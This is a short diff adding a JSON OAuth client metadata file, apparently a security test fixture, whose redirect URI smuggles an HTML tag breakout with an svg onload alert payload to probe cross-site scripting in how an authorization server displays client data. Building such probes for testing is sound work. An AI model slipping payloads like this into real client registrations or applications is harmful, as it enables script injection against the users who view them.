@@ -1,0 +1,8 @@
+{
+ "client_id": "https://vhailors.github.io/rc-1c0dd6-inject/q2.json",
+ "client_name": "q2-tag-breakout",
+ "redirect_uris": [
+  "http://127.0.0.1:8787/oauth/callback\"><svg onload=alert(1)>"
+ ],
+ "token_endpoint_auth_method": "none"
+}
